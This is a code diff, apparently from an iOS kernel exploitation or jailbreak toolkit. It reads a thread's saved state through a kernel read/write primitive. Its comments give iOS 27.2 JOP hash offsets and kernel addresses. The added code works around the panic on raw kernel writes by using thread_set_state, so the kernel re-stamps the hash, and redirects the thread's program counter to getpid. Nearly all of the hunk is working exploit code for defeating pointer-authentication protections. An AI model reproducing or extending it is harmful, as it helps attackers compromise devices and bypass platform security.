@@ -578,13 +578,37 @@ static int rc_statetest_pipe(void)
     uint64_t pc = statePtr ? kread64(statePtr + RC_OFF_STATE_PC) : 0;
     uint64_t lr = statePtr ? kread64(statePtr + RC_OFF_STATE_LR) : 0;
     uint64_t sp = statePtr ? kread64(statePtr + RC_OFF_STATE_SP) : 0;
-    NSLog(@"[rc] state ptr=%#llx pc=%#llx lr=%#llx sp=%#llx", statePtr, pc, lr, sp);
+    // iOS 27.2 user thread-state JOP (kernel static 0xa1ad0fc verify /
+    // 0xa1ad0a8 stamp, slide-adjusted): the saved state carries a PACGA hash
+    // at +0x128 over (pc +0x108, cpsr +0x110, lr +0xf8, x16/x17 at +0x88).
+    // Every kernel return to EL0 re-verifies it and panics with "JOP Hash
+    // Mismatch Detected (PC, CPSR, or LR corruption)".  A raw krw write of
+    // the state therefore kills the kernel; the state has to be changed
+    // through thread_set_state so the kernel re-stamps the hash.
+    uint64_t jopHash = statePtr ? kread64(statePtr + 0x128) : 0;
+    uint64_t jx16 = statePtr ? kread64(statePtr + 0x88) : 0;
+    uint64_t jx17 = statePtr ? kread64(statePtr + 0x90) : 0;
+    uint64_t cpsr = statePtr ? kread64(statePtr + 0x110) : 0;
+    NSLog(@"[rc] state ptr=%#llx pc=%#llx lr=%#llx sp=%#llx cpsr=%#llx "
+          "x16=%#llx x17=%#llx jophash=%#llx",
+          statePtr, pc, lr, sp, cpsr, jx16, jx17, jopHash);
 
     int ok = 0;
     if (statePtr && pc != 0 && lr == 0x401) {
-        uint64_t newPc = (uint64_t)(uintptr_t)getpidPtr;
-        int w = krw_kwritebuf(statePtr + RC_OFF_STATE_PC, &newPc, 8);
-        NSLog(@"[rc] state PC patch -> getpid w=%d", w);
+        // Suspend the blocked thread, install the patched state through the
+        // sanctioned Mach entry (kernel stamps the JOP hash), then resume.
+        kern_return_t sk = thread_suspend(thr);
+        rc_thread_state64 ns;
+        memset(&ns, 0, sizeof(ns));
+        ns.__pc = (uint64_t)(uintptr_t)getpidPtr;
+        ns.__lr = 0x401;
+        ns.__sp = sp ? sp : st.__sp;
+        kern_return_t setk = thread_set_state(thr, ARM_THREAD_STATE64,
+            (thread_state_t)&ns, ARM_THREAD_STATE64_COUNT);
+        kern_return_t rk = thread_resume(thr);
+        NSLog(@"[rc] state legit set suspend=%#x(%s) set=%#x(%s) resume=%#x(%s)",
+              sk, mach_error_string(sk), setk, mach_error_string(setk),
+              rk, mach_error_string(rk));
         char b = 0x41;
         ssize_t wr = write(fds[1], &b, 1);
         NSLog(@"[rc] wake write=%zd", wr);
